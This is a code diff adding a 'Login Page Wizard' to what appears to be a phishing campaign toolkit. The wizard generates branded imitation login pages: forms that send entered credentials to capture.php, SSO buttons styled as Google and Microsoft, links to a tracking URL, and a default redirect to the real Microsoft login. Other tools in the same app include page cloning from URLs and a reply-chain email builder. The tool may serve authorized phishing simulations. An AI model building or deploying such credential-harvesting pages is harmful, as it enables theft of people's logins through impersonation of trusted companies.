@@ -997,6 +997,21 @@
         }
         input[type="text"]:focus { border-color: var(--accent); }
         .field-hint { font-size: 11px; color: var(--text3); margin-top: 5px; }
+        /* Page Wizard controls */
+        #view-pagewiz .pw-sec { padding: 14px 0; border-bottom: 1px solid var(--border); }
+        #view-pagewiz .pw-sec:first-of-type { padding-top: 0; }
+        #view-pagewiz .pw-sec-h { font-size: 11px; font-weight: 700; letter-spacing: .6px; text-transform: uppercase; color: var(--text3); margin-bottom: 12px; }
+        #view-pagewiz select, #view-pagewiz input[type="number"] {
+            width: 100%; padding: 8px 10px; font-size: 13px; border: 1px solid var(--border);
+            border-radius: 4px; font-family: inherit; background: var(--bg-input); color: var(--text); outline: none;
+        }
+        #view-pagewiz input[type="number"] { width: auto; }
+        #view-pagewiz select:focus, #view-pagewiz input:focus { border-color: var(--accent); }
+        #view-pagewiz .pw-swatch { width: 22px; height: 22px; border-radius: 50%; border: 2px solid transparent; cursor: pointer; padding: 0; }
+        #view-pagewiz .pw-swatch.sel { border-color: var(--text); box-shadow: 0 0 0 2px var(--bg-input), 0 0 0 4px var(--accent); }
+        #view-pagewiz .pw-grad-chip { width: 42px; height: 24px; border-radius: 4px; border: 1px solid var(--border); cursor: pointer; padding: 0; }
+        #view-pagewiz .pw-link-row { display: flex; gap: 8px; align-items: center; }
+        #view-pagewiz .pw-link-row input { flex: 1; }
         .cloner-actions {
             padding: 16px 24px; border-top: 1px solid var(--border);
             display: flex; flex-direction: column; gap: 8px;
@@ -1767,6 +1782,7 @@
                 <button class="tools-dropdown-item" onclick="showSignatureTool()"><span data-icon="mail"></span> Email Signature Creator</button>
                 <button class="tools-dropdown-item" onclick="showReChainTool()"><span data-icon="mail"></span> RE: Reply-Chain Builder</button>
                 <button class="tools-dropdown-item" onclick="showBlocksTool()"><span data-icon="grid"></span> Page Blocks (Forgot / SSO)</button>
+                <button class="tools-dropdown-item" onclick="showPageWizard()"><span data-icon="layout"></span> Login Page Wizard</button>
             </div>
         </div>
     </nav>
@@ -1795,6 +1811,7 @@
     <button class="mobile-nav-item sub" onclick="mnav(showSignatureTool)">Email Signature Creator</button>
     <button class="mobile-nav-item sub" onclick="mnav(showReChainTool)">RE: Reply-Chain Builder</button>
     <button class="mobile-nav-item sub" onclick="mnav(showBlocksTool)">Page Blocks (Forgot / SSO)</button>
+    <button class="mobile-nav-item sub" onclick="mnav(showPageWizard)">Login Page Wizard</button>
     <button class="mobile-nav-item" onclick="mnav(showSettings)">Settings</button>
     <div class="mobile-nav-version" id="mobile-nav-version"></div>
 </div>
@@ -1969,6 +1986,7 @@
             <div class="lib-countbar"><div class="lib-count" id="lib-login-count"></div><div class="lib-viewtoggle" id="lib-login-viewtoggle"></div></div>
             <div class="lib-grid" id="lib-login-grid"></div>
             <div style="margin-top:24px;padding-top:16px;border-top:1px solid var(--border);display:flex;gap:10px;flex-wrap:wrap;">
+                <button class="btn btn-secondary" onclick="showPageWizard()" style="font-size:13px;display:inline-flex;align-items:center;gap:7px;"><span data-icon="layout"></span> Build with wizard</button>
                 <button class="btn btn-secondary" onclick="showCreateNew('login')" style="font-size:13px;display:inline-flex;align-items:center;gap:7px;"><span data-icon="plus-square"></span> Create New — paste HTML</button>
                 <button class="btn btn-ghost" onclick="showCloner()" style="font-size:13px;display:inline-flex;align-items:center;gap:7px;"><span data-icon="link"></span> Clone a new page from URL</button>
             </div>
@@ -2189,6 +2207,157 @@
                         </span>
                     </div>
                     <textarea id="blk-html" class="b64-ta" readonly rows="6"></textarea>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ═══════════════════════════════════════════
+     PAGE WIZARD (guided custom login-page builder)
+═══════════════════════════════════════════ -->
+<div id="view-pagewiz" class="view">
+    <div class="page">
+        <div class="home-header" style="margin-bottom:18px;display:flex;align-items:flex-start;gap:12px;">
+            <button class="btn btn-ghost" onclick="pwBack()" style="padding:4px 10px;">&#8592;</button>
+            <div>
+                <h2>Login Page Wizard</h2>
+                <p>Build a custom login page step by step &mdash; background, theme, layout style, form behavior, and optional blocks &mdash; then save it to the library as a regular template. Forgot-password, SSO, and extra links inherit your theme and wire to <code>{{.URL}}</code>. The form captures to <code>capture.php</code>.</p>
+            </div>
+        </div>
+
+        <div class="resp-grid-2" style="display:grid;grid-template-columns:minmax(340px,1fr) minmax(360px,1.15fr);gap:22px;align-items:start;">
+            <!-- Controls -->
+            <div style="background:var(--panel,#161b22);border:1px solid var(--border);border-radius:12px;padding:20px;max-height:calc(100vh - 150px);overflow:auto;">
+
+                <!-- Basics -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Basics</div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;">
+                        <div><label class="field-label" for="pw-title">Library title</label><input type="text" id="pw-title" placeholder="e.g. Acme VPN Portal"></div>
+                        <div><label class="field-label" for="pw-company">Company name</label><input type="text" id="pw-company" placeholder="Acme Corp" oninput="pwCapture()"></div>
+                    </div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:12px;">
+                        <div><label class="field-label" for="pw-heading">Heading</label><input type="text" id="pw-heading" placeholder="Sign in" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-subtitle">Subtitle</label><input type="text" id="pw-subtitle" placeholder="to continue to your account" oninput="pwCapture()"></div>
+                    </div>
+                    <div style="margin-top:12px;"><label class="field-label" for="pw-footer">Footer text</label><input type="text" id="pw-footer" placeholder="© 2026 Acme Corp. All rights reserved." oninput="pwCapture()"></div>
+                </div>
+
+                <!-- Logo -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Logo</div>
+                    <label class="field-label" for="pw-logo-mode">Source</label>
+                    <select id="pw-logo-mode" onchange="pwCapture()"><option value="none">None</option><option value="text">Text wordmark</option><option value="image">Image URL / data URI</option><option value="project">Reuse project logo</option></select>
+                    <div id="pw-logo-text-wrap" style="margin-top:10px;display:none;"><label class="field-label" for="pw-logo-text">Wordmark text</label><input type="text" id="pw-logo-text" placeholder="ACME" oninput="pwCapture()"></div>
+                    <div id="pw-logo-url-wrap" style="margin-top:10px;display:none;"><label class="field-label" for="pw-logo-url">Image URL or data URI</label><input type="text" id="pw-logo-url" placeholder="https://… or data:image/png;base64,…" oninput="pwCapture()"></div>
+                    <div id="pw-logo-proj-note" class="field-hint" style="display:none;"></div>
+                </div>
+
+                <!-- Background -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Background</div>
+                    <label class="field-label" for="pw-bg-type">Type</label>
+                    <select id="pw-bg-type" onchange="pwCapture()"><option value="solid">Solid color</option><option value="gradient">Gradient</option><option value="image">Image URL</option></select>
+                    <div id="pw-bg-solid-wrap" style="margin-top:10px;">
+                        <label class="field-label" for="pw-bg-color">Color</label>
+                        <input type="color" id="pw-bg-color" value="#f3f4f6" oninput="pwSyncHex('pw-bg-color','pw-bg-color-hex');pwCapture()" style="width:54px;height:34px;padding:2px;vertical-align:middle;">
+                        <input type="text" id="pw-bg-color-hex" value="#f3f4f6" oninput="pwSyncHex('pw-bg-color-hex','pw-bg-color');pwCapture()" style="width:110px;margin-left:8px;vertical-align:middle;">
+                    </div>
+                    <div id="pw-bg-grad-wrap" style="margin-top:10px;display:none;">
+                        <div style="display:flex;gap:16px;flex-wrap:wrap;align-items:center;">
+                            <label style="font-size:12px;color:var(--text2);">From <input type="color" id="pw-grad-from" value="#1e3a8a" oninput="pwCapture()" style="width:44px;height:30px;padding:2px;vertical-align:middle;"></label>
+                            <label style="font-size:12px;color:var(--text2);">To <input type="color" id="pw-grad-to" value="#2563eb" oninput="pwCapture()" style="width:44px;height:30px;padding:2px;vertical-align:middle;"></label>
+                            <label style="font-size:12px;color:var(--text2);">Angle <input type="number" id="pw-grad-angle" value="135" min="0" max="360" oninput="pwCapture()" style="width:64px;"></label>
+                        </div>
+                        <div id="pw-grad-presets" style="display:flex;gap:8px;flex-wrap:wrap;margin-top:10px;"></div>
+                    </div>
+                    <div id="pw-bg-image-wrap" style="margin-top:10px;display:none;">
+                        <label class="field-label" for="pw-bg-image">Image URL</label>
+                        <input type="text" id="pw-bg-image" placeholder="https://…/photo.jpg" oninput="pwCapture()">
+                        <label style="font-size:12px;color:var(--text2);display:block;margin-top:8px;">Darken overlay <input type="range" id="pw-bg-dim" min="0" max="80" value="35" oninput="pwCapture()" style="vertical-align:middle;width:140px;"> <span id="pw-bg-dim-val">35%</span></label>
+                    </div>
+                </div>
+
+                <!-- Theme & style -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Theme &amp; style</div>
+                    <div style="display:flex;gap:16px;flex-wrap:wrap;align-items:center;">
+                        <label style="font-size:12px;color:var(--text2);">Theme color
+                            <input type="color" id="pw-theme" value="#2563eb" oninput="pwSyncHex('pw-theme','pw-theme-hex');pwCapture()" style="width:44px;height:30px;padding:2px;vertical-align:middle;">
+                        </label>
+                        <input type="text" id="pw-theme-hex" value="#2563eb" oninput="pwSyncHex('pw-theme-hex','pw-theme');pwCapture()" style="width:110px;">
+                    </div>
+                    <div id="pw-theme-swatches" style="display:flex;gap:8px;flex-wrap:wrap;margin-top:10px;"></div>
+                    <label class="field-label" for="pw-style" style="margin-top:14px;">Layout style</label>
+                    <select id="pw-style" onchange="pwCapture()">
+                        <option value="card-center">Centered card</option>
+                        <option value="split-panel">Split panel (brand side)</option>
+                        <option value="minimal">Minimal / borderless</option>
+                        <option value="top-bar">Top accent bar</option>
+                        <option value="glass">Glass (frosted over background)</option>
+                    </select>
+                </div>
+
+                <!-- Form -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Form</div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;">
+                        <div><label class="field-label" for="pw-id-field">Identifier</label><select id="pw-id-field" onchange="pwCapture()"><option value="email">Email</option><option value="username">Username</option></select></div>
+                        <div><label class="field-label" for="pw-flow">Flow</label><select id="pw-flow" onchange="pwCapture()"><option value="single">Single page</option><option value="two-step">Two-step (email → password)</option></select></div>
+                    </div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:12px;">
+                        <div><label class="field-label" for="pw-btn-text">Button text</label><input type="text" id="pw-btn-text" placeholder="Sign in" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-btn-style">Button style</label><select id="pw-btn-style" onchange="pwCapture()"><option value="solid">Solid</option><option value="gradient">Gradient</option><option value="outline">Outline</option><option value="pill">Pill</option></select></div>
+                    </div>
+                    <label style="font-size:13px;color:var(--text2);display:flex;align-items:center;gap:8px;margin-top:12px;"><input type="checkbox" id="pw-remember" onchange="pwCapture()"> Show "Keep me signed in"</label>
+                    <div style="margin-top:12px;"><label class="field-label" for="pw-redirect">Redirect after submit</label><input type="text" id="pw-redirect" value="https://login.microsoftonline.com/" oninput="pwCapture()"></div>
+                </div>
+
+                <!-- Blocks & links -->
+                <div class="pw-sec" style="border-bottom:none;">
+                    <div class="pw-sec-h">Blocks &amp; links</div>
+                    <label style="font-size:13px;color:var(--text2);display:flex;align-items:center;gap:8px;"><input type="checkbox" id="pw-forgot-on" onchange="pwCapture()"> Forgot-password link</label>
+                    <div id="pw-forgot-wrap" style="margin-top:8px;display:none;padding-left:24px;"><input type="text" id="pw-forgot-text" value="Forgot password?" oninput="pwCapture()" placeholder="Link text"></div>
+
+                    <label style="font-size:13px;color:var(--text2);display:flex;align-items:center;gap:8px;margin-top:14px;"><input type="checkbox" id="pw-sso-on" onchange="pwCapture()"> SSO buttons</label>
+                    <div id="pw-sso-wrap" style="margin-top:8px;display:none;padding-left:24px;">
+                        <div id="pw-sso-providers" style="display:flex;flex-direction:column;gap:6px;"></div>
+                        <label style="font-size:12px;color:var(--text2);display:block;margin-top:8px;">Divider text <input type="text" id="pw-sso-divider" value="or" oninput="pwCapture()" style="width:120px;"></label>
+                    </div>
+
+                    <div style="margin-top:16px;display:flex;align-items:center;justify-content:space-between;">
+                        <span class="field-label" style="margin:0;">Extra links</span>
+                        <button type="button" class="btn btn-ghost btn-sm" onclick="pwAddLink()">+ Add link</button>
+                    </div>
+                    <div id="pw-links" style="margin-top:8px;display:flex;flex-direction:column;gap:8px;"></div>
+                </div>
+
+                <!-- Save -->
+                <div class="pw-sec" style="border-top:1px solid var(--border);border-bottom:none;padding-top:16px;margin-top:4px;">
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;">
+                        <div><label class="field-label" for="pw-cat">Category</label><input type="text" id="pw-cat" list="pw-cat-list" placeholder="Custom"><datalist id="pw-cat-list"></datalist></div>
+                        <div><label class="field-label" for="pw-tags">Tags</label><input type="text" id="pw-tags" placeholder="vpn, portal"></div>
+                    </div>
+                    <div style="display:flex;gap:10px;margin-top:14px;flex-wrap:wrap;">
+                        <button class="btn btn-primary" onclick="pwSave()">Add to Library</button>
+                        <button class="btn btn-ghost" onclick="copyText(pwGen(pwState), this)">Copy HTML</button>
+                        <button class="btn btn-ghost" onclick="pwDownload()">Download</button>
+                        <span id="pw-status" style="font-size:12px;color:var(--text3);align-self:center;"></span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Preview -->
+            <div style="position:sticky;top:16px;">
+                <div style="background:var(--panel,#161b22);border:1px solid var(--border);border-radius:12px;padding:20px;">
+                    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+                        <div style="font-size:12px;color:var(--text2);">Live preview</div>
+                        <div id="pw-flow-note" style="font-size:11px;color:var(--text3);"></div>
+                    </div>
+                    <div style="background:#fff;border:1px solid var(--border);border-radius:8px;overflow:hidden;height:540px;">
+                        <iframe id="pw-preview-frame" sandbox="allow-same-origin" style="width:100%;height:100%;border:0;background:#fff;"></iframe>
+                    </div>
                 </div>
             </div>
         </div>
@@ -3122,7 +3291,7 @@
 
 // ── App version ────────────────────────────────────────────────────────────────
 // Bump on every commit so the running build can be verified against the repo.
-const APP_VERSION = '2.30.0';
+const APP_VERSION = '2.31.0';
 function renderAppVersion() {
     const nav = document.getElementById('nav-version');
     if (nav) nav.textContent = 'v' + APP_VERSION;
@@ -8831,6 +9000,328 @@ function blkDownload() {
     const a = document.createElement('a');
     a.href = URL.createObjectURL(blob);
     a.download = (blkState.type === 'sso' ? 'sso-block' : 'forgot-block') + '.html';
+    document.body.appendChild(a); a.click(); a.remove();
+    setTimeout(() => URL.revokeObjectURL(a.href), 1000);
+}
+
+// ── Page Wizard: guided custom login-page builder ───────────────────────────────
+// Builds a standalone login page (capture.php POST + {{.URL}} links) from structured
+// options, then saves it through the Phase-1 custom-login store (pretext_templates,
+// manual:true) so it becomes a first-class library template. Forgot / SSO / extra-link
+// blocks inherit the theme color. Reuses SSO_PROVIDERS + ssoIcon from the Blocks tool.
+
+const PW_THEME_SWATCHES = ['#2563eb','#0067b8','#dc2626','#059669','#7c3aed','#ea580c','#0891b2','#111827'];
+const PW_GRADIENTS = [
+    { from:'#1e3a8a', to:'#2563eb', angle:135 },
+    { from:'#0f2027', to:'#2c5364', angle:135 },
+    { from:'#4338ca', to:'#7c3aed', angle:135 },
+    { from:'#0ea5e9', to:'#2563eb', angle:160 },
+    { from:'#334155', to:'#0f172a', angle:135 },
+    { from:'#be123c', to:'#f97316', angle:135 }
+];
+const PW_SSO_DEFAULT = ['google','microsoft'];
+
+const pwState = {
+    company:'', heading:'Sign in', subtitle:'', footer:'',
+    logoMode:'none', logoText:'', logoUrl:'', projectLogo:'',
+    bgType:'solid', bgColor:'#f3f4f6', gradFrom:'#1e3a8a', gradTo:'#2563eb', gradAngle:135, bgImage:'', bgDim:35,
+    theme:'#2563eb', style:'card-center',
+    idField:'email', flow:'single', btnText:'Sign in', btnStyle:'solid', remember:false, redirect:'https://login.microsoftonline.com/',
+    forgotOn:false, forgotText:'Forgot password?',
+    ssoOn:false, ssoProviders:['google','microsoft'], ssoDivider:'or',
+    links:[]
+};
+
+function pwNorm(hex) {
+    hex = String(hex || '').trim();
+    if (/^#?[0-9a-fA-F]{3}$/.test(hex)) { hex = hex.replace('#',''); return '#' + hex.split('').map(c => c + c).join(''); }
+    if (/^#?[0-9a-fA-F]{6}$/.test(hex)) return '#' + hex.replace('#','');
+    return null;
+}
+function pwShade(hex, pct) {
+    const h = pwNorm(hex) || '#2563eb';
+    let n = parseInt(h.slice(1), 16), r = (n>>16)&255, g = (n>>8)&255, b = n&255, f = pct/100;
+    r = Math.round(r + (f<0 ? r*f : (255-r)*f));
+    g = Math.round(g + (f<0 ? g*f : (255-g)*f));
+    b = Math.round(b + (f<0 ? b*f : (255-b)*f));
+    return '#' + ((1<<24) + (r<<16) + (g<<8) + b).toString(16).slice(1);
+}
+function pwRgba(hex, a) {
+    const h = pwNorm(hex) || '#2563eb'; const n = parseInt(h.slice(1), 16);
+    return 'rgba(' + ((n>>16)&255) + ',' + ((n>>8)&255) + ',' + (n&255) + ',' + a + ')';
+}
+function pwSyncHex(changedId, otherId) {
+    const a = document.getElementById(changedId), b = document.getElementById(otherId);
+    if (!a || !b) return;
+    if (a.type === 'color') b.value = a.value;
+    else { const v = pwNorm(a.value); if (v) b.value = v; }
+}
+function pwSet(id, v) { const el = document.getElementById(id); if (el) el.value = v; }
+function pwCheck(id, v) { const el = document.getElementById(id); if (el) el.checked = !!v; }
+
+function pwRenderSwatches() {
+    const host = document.getElementById('pw-theme-swatches');
+    if (host) host.innerHTML = PW_THEME_SWATCHES.map(c => `<button type="button" class="pw-swatch" style="background:${c};" title="${c}" onclick="pwPickTheme('${c}')"></button>`).join('');
+    const gh = document.getElementById('pw-grad-presets');
+    if (gh) gh.innerHTML = PW_GRADIENTS.map((g, i) => `<button type="button" class="pw-grad-chip" style="background:linear-gradient(${g.angle}deg,${g.from},${g.to});" title="Gradient ${i+1}" onclick="pwPickGrad(${i})"></button>`).join('');
+}
+function pwPickTheme(c) { pwSet('pw-theme', c); pwSet('pw-theme-hex', c); pwCapture(); }
+function pwPickGrad(i) { const g = PW_GRADIENTS[i]; pwSet('pw-grad-from', g.from); pwSet('pw-grad-to', g.to); pwSet('pw-grad-angle', g.angle); pwCapture(); }
+function pwMarkThemeSwatch() {
+    const host = document.getElementById('pw-theme-swatches'); if (!host) return;
+    Array.from(host.children).forEach(ch => ch.classList.toggle('sel', (ch.getAttribute('title') || '').toLowerCase() === String(pwState.theme).toLowerCase()));
+}
+function pwRenderProviders() {
+    const host = document.getElementById('pw-sso-providers'); if (!host) return;
+    host.innerHTML = SSO_ORDER.map(k => {
+        const checked = pwState.ssoProviders.indexOf(k) >= 0 ? 'checked' : '';
+        return `<label style="display:flex;align-items:center;gap:8px;font-size:13px;color:var(--text2);cursor:pointer;"><input type="checkbox" id="pw-sso-${k}" ${checked} onchange="pwCapture()"> ${escHtml(SSO_PROVIDERS[k].label)}</label>`;
+    }).join('');
+}
+function pwAddLink() { pwState.links.push({ text:'', url:'{{.URL}}' }); pwRenderLinks(); pwRender(); }
+function pwRemoveLink(i) { pwState.links.splice(i, 1); pwRenderLinks(); pwRender(); }
+function pwRenderLinks() {
+    const host = document.getElementById('pw-links'); if (!host) return;
+    host.innerHTML = pwState.links.map((l, i) =>
+        `<div class="pw-link-row"><input type="text" placeholder="Label" value="${escHtml(l.text)}" oninput="pwState.links[${i}].text=this.value;pwRender()"><input type="text" placeholder="{{.URL}}" value="${escHtml(l.url)}" oninput="pwState.links[${i}].url=this.value;pwRender()"><button type="button" class="btn btn-ghost btn-sm" onclick="pwRemoveLink(${i})" title="Remove">&times;</button></div>`
+    ).join('');
+}
+
+function pwCapture() {
+    const g = id => { const el = document.getElementById(id); return el ? el.value : ''; };
+    const ck = id => { const el = document.getElementById(id); return !!(el && el.checked); };
+    pwState.company  = g('pw-company');  pwState.heading = g('pw-heading'); pwState.subtitle = g('pw-subtitle'); pwState.footer = g('pw-footer');
+    pwState.logoMode = g('pw-logo-mode') || 'none'; pwState.logoText = g('pw-logo-text'); pwState.logoUrl = g('pw-logo-url');
+    pwState.bgType   = g('pw-bg-type') || 'solid'; pwState.bgColor = pwNorm(g('pw-bg-color')) || '#f3f4f6';
+    pwState.gradFrom = pwNorm(g('pw-grad-from')) || '#1e3a8a'; pwState.gradTo = pwNorm(g('pw-grad-to')) || '#2563eb'; pwState.gradAngle = parseInt(g('pw-grad-angle'), 10) || 135;
+    pwState.bgImage  = g('pw-bg-image'); pwState.bgDim = isNaN(parseInt(g('pw-bg-dim'), 10)) ? 35 : parseInt(g('pw-bg-dim'), 10);
+    pwState.theme    = pwNorm(g('pw-theme')) || '#2563eb'; pwState.style = g('pw-style') || 'card-center';
+    pwState.idField  = g('pw-id-field') || 'email'; pwState.flow = g('pw-flow') || 'single';
+    pwState.btnText  = g('pw-btn-text'); pwState.btnStyle = g('pw-btn-style') || 'solid';
+    pwState.remember = ck('pw-remember'); pwState.redirect = g('pw-redirect') || 'https://login.microsoftonline.com/';
+    pwState.forgotOn = ck('pw-forgot-on'); pwState.forgotText = g('pw-forgot-text') || 'Forgot password?';
+    pwState.ssoOn    = ck('pw-sso-on'); pwState.ssoDivider = g('pw-sso-divider');
+    pwState.ssoProviders = SSO_ORDER.filter(k => ck('pw-sso-' + k));
+    // conditional UI
+    const show = (id, on) => { const el = document.getElementById(id); if (el) el.style.display = on ? 'block' : 'none'; };
+    show('pw-logo-text-wrap', pwState.logoMode === 'text');
+    show('pw-logo-url-wrap',  pwState.logoMode === 'image');
+    const pn = document.getElementById('pw-logo-proj-note');
+    if (pn) { pn.style.display = pwState.logoMode === 'project' ? 'block' : 'none';
+        pn.innerHTML = pwState.projectLogo ? 'Using the uploaded project logo.' : 'No project logo uploaded yet — add one in a campaign’s Project settings, or choose Image URL.'; }
+    show('pw-bg-solid-wrap', pwState.bgType === 'solid');
+    show('pw-bg-grad-wrap',  pwState.bgType === 'gradient');
+    show('pw-bg-image-wrap', pwState.bgType === 'image');
+    const dv = document.getElementById('pw-bg-dim-val'); if (dv) dv.textContent = pwState.bgDim + '%';
+    show('pw-forgot-wrap', pwState.forgotOn);
+    show('pw-sso-wrap', pwState.ssoOn);
+    pwMarkThemeSwatch();
+    pwRender();
+}
+
+function pwSsoHtml(s) {
+    const keys = (s.ssoProviders && s.ssoProviders.length) ? s.ssoProviders : ['google'];
+    const div = (s.ssoDivider || '').trim() ? `<div class="pw-divider">${escHtml(s.ssoDivider.trim())}</div>` : '';
+    const btns = keys.map(k => {
+        const p = SSO_PROVIDERS[k]; if (!p) return '';
+        return `<a href="{{.URL}}" class="pw-sso-btn">${ssoIcon(k)}<span>Continue with ${escHtml(p.label)}</span></a>`;
+    }).join('\n');
+    return `<div class="pw-sso">${div}${btns}</div>`;
+}
+
+function pwCss(s, c) {
+    let base = `*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;min-height:100vh;color:#1f2937;background:${c.bodyBg};}
+.pw-wrap{display:flex;align-items:center;justify-content:center;min-height:100vh;padding:40px 20px;}
+.pw-card{width:100%;max-width:400px;}
+.pw-logo-img{max-height:46px;max-width:210px;margin-bottom:18px;display:block;}
+.pw-logo-text{font-size:22px;font-weight:700;color:${c.accent};margin-bottom:18px;letter-spacing:.5px;}
+.pw-company{font-size:12px;font-weight:600;color:#6b7280;margin-bottom:4px;text-transform:uppercase;letter-spacing:.6px;}
+h1{font-size:24px;font-weight:600;margin-bottom:6px;color:#111827;}
+.pw-sub{font-size:14px;color:#6b7280;margin-bottom:24px;}
+.pw-field{margin-bottom:16px;}
+.pw-field label{display:block;font-size:13px;color:#374151;margin-bottom:6px;font-weight:500;}
+.pw-field input{width:100%;padding:11px 13px;border:1px solid #d1d5db;border-radius:8px;font-size:14px;outline:none;transition:border-color .15s,box-shadow .15s;background:#fff;color:#111;}
+.pw-field input:focus{border-color:${c.accent};box-shadow:0 0 0 3px ${c.accentL};}
+.pw-btn{width:100%;padding:12px;border-radius:${c.btnRadius};font-size:15px;font-weight:600;cursor:pointer;${c.btn}transition:opacity .15s,background .15s;}
+.pw-btn:hover{opacity:.92;}
+.pw-remember{display:flex;align-items:center;gap:8px;font-size:13px;color:#4b5563;margin-bottom:16px;}
+.pw-forgot{margin:-2px 0 16px;font-size:13px;}
+.pw-forgot a{color:${c.accent};text-decoration:none;}
+.pw-footer{text-align:center;margin-top:26px;font-size:12px;color:#9ca3af;}
+.pw-extra{text-align:center;margin-top:18px;font-size:13px;}
+.pw-extra a{color:${c.accent};text-decoration:none;margin:0 8px;}
+.pw-id-chip{display:inline-flex;align-items:center;background:#f3f4f6;border:1px solid #e5e7eb;border-radius:999px;padding:6px 14px;font-size:13px;color:#374151;margin-bottom:18px;}
+.pw-sso{margin:4px 0;}
+.pw-divider{display:flex;align-items:center;gap:12px;color:#9ca3af;font-size:13px;margin:18px 0;}
+.pw-divider::before,.pw-divider::after{content:"";flex:1;height:1px;background:#e5e7eb;}
+.pw-sso-btn{display:flex;width:100%;align-items:center;justify-content:center;gap:10px;box-sizing:border-box;padding:11px 16px;background:#fff;color:#374151;border:1px solid #d1d5db;border-radius:8px;text-decoration:none;font-size:14px;font-weight:500;margin-bottom:10px;transition:background .15s;}
+.pw-sso-btn:hover{background:#f9fafb;}
+`;
+    if (s.style === 'card-center') {
+        base += `.pw-card{background:#fff;border-radius:14px;padding:40px 36px;box-shadow:0 10px 40px rgba(0,0,0,.14);}\n`;
+    } else if (s.style === 'minimal') {
+        base += `.pw-card{background:transparent;padding:0;max-width:360px;}\n`;
+    } else if (s.style === 'top-bar') {
+        base += `.pw-topbar{background:${c.accent};padding:0 28px;display:flex;align-items:center;min-height:62px;}
+.pw-topbar .pw-logo-img{margin:0;max-height:32px;}
+.pw-topbar .pw-logo-text{margin:0;color:#fff;}
+.pw-wrap{padding-top:52px;align-items:flex-start;min-height:calc(100vh - 62px);}
+.pw-card{background:#fff;border-radius:14px;padding:40px 36px;box-shadow:0 10px 40px rgba(0,0,0,.12);}\n`;
+    } else if (s.style === 'glass') {
+        base += `.pw-card{background:rgba(255,255,255,0.14);backdrop-filter:blur(16px) saturate(140%);-webkit-backdrop-filter:blur(16px) saturate(140%);border:1px solid rgba(255,255,255,0.3);border-radius:16px;padding:40px 36px;box-shadow:0 10px 40px rgba(0,0,0,.25);}
+.pw-card h1,.pw-card .pw-company{color:#fff;}
+.pw-card .pw-sub{color:rgba(255,255,255,.85);}
+.pw-field label{color:#fff;}
+.pw-field input{background:rgba(255,255,255,.92);border-color:rgba(255,255,255,.4);}
+.pw-remember{color:#fff;}
+.pw-footer{color:rgba(255,255,255,.8);}
+.pw-logo-text{color:#fff;}\n`;
+    } else if (s.style === 'split-panel') {
+        base += `.pw-split{display:flex;min-height:100vh;}
+.pw-left{flex:1;background:${c.leftBg};color:#fff;display:flex;flex-direction:column;justify-content:center;padding:56px 48px;position:relative;overflow:hidden;}
+.pw-left .pw-logo-text{color:#fff;}
+.pw-left-h{font-size:30px;font-weight:300;margin:14px 0 10px;}
+.pw-left-p{font-size:15px;opacity:.85;max-width:320px;line-height:1.5;}
+.pw-right{flex:1;display:flex;align-items:center;justify-content:center;background:#fff;padding:40px;}
+.pw-right .pw-card{max-width:360px;}
+@media(max-width:720px){.pw-split{flex-direction:column;}.pw-left{padding:40px 32px;}}\n`;
+    }
+    return base;
+}
+
+function pwGen(s) {
+    const esc = escHtml;
+    const accent = pwNorm(s.theme) || '#2563eb';
+    const accentD = pwShade(accent, -16);
+    const accentL = pwRgba(accent, 0.15);
+    let bodyBg;
+    if (s.bgType === 'gradient') bodyBg = `linear-gradient(${s.gradAngle || 135}deg, ${pwNorm(s.gradFrom) || '#1e3a8a'} 0%, ${pwNorm(s.gradTo) || '#2563eb'} 100%)`;
+    else if (s.bgType === 'image' && s.bgImage) { const d = (s.bgDim || 0) / 100; bodyBg = `linear-gradient(rgba(0,0,0,${d}),rgba(0,0,0,${d})), url('${String(s.bgImage).replace(/'/g, '%27')}') center/cover no-repeat fixed`; }
+    else bodyBg = pwNorm(s.bgColor) || '#f3f4f6';
+    const leftBg = (s.bgType === 'gradient') ? bodyBg : `linear-gradient(160deg, ${accent}, ${accentD})`;
+
+    let btn;
+    if (s.btnStyle === 'gradient') btn = `background:linear-gradient(135deg,${accent},${accentD});color:#fff;border:none;`;
+    else if (s.btnStyle === 'outline') btn = `background:transparent;color:${accent};border:1.5px solid ${accent};`;
+    else btn = `background:${accent};color:#fff;border:none;`;
+    const btnRadius = s.btnStyle === 'pill' ? '999px' : '8px';
+
+    let logo = '';
+    if (s.logoMode === 'image' && s.logoUrl) logo = `<img src="${esc(s.logoUrl)}" alt="${esc(s.company || 'Logo')}" class="pw-logo-img">`;
+    else if (s.logoMode === 'project' && s.projectLogo) logo = `<img src="${esc(s.projectLogo)}" alt="${esc(s.company || 'Logo')}" class="pw-logo-img">`;
+    else if (s.logoMode === 'text' && (s.logoText || s.company)) logo = `<div class="pw-logo-text">${esc(s.logoText || s.company)}</div>`;
+
+    const idType = s.idField === 'username' ? 'text' : 'email';
+    const idLabel = s.idField === 'username' ? 'Username' : 'Email';
+    const idPh = s.idField === 'username' ? 'username' : ('you@' + ((s.company || 'company').toLowerCase().replace(/[^a-z0-9]/g, '') || 'company') + '.com');
+    const heading = s.heading || 'Sign in';
+    const companyHtml = s.company ? `<div class="pw-company">${esc(s.company)}</div>` : '';
+    const subtitleHtml = s.subtitle ? `<p class="pw-sub">${esc(s.subtitle)}</p>` : '';
+    const rememberHtml = s.remember ? `<label class="pw-remember"><input type="checkbox"> Keep me signed in</label>` : '';
+    const btnText = esc(s.btnText || 'Sign in');
+    const forgotHtml = s.forgotOn ? `<div class="pw-forgot"><a href="{{.URL}}">${esc(s.forgotText || 'Forgot password?')}</a></div>` : '';
+    const ssoHtml = s.ssoOn ? pwSsoHtml(s) : '';
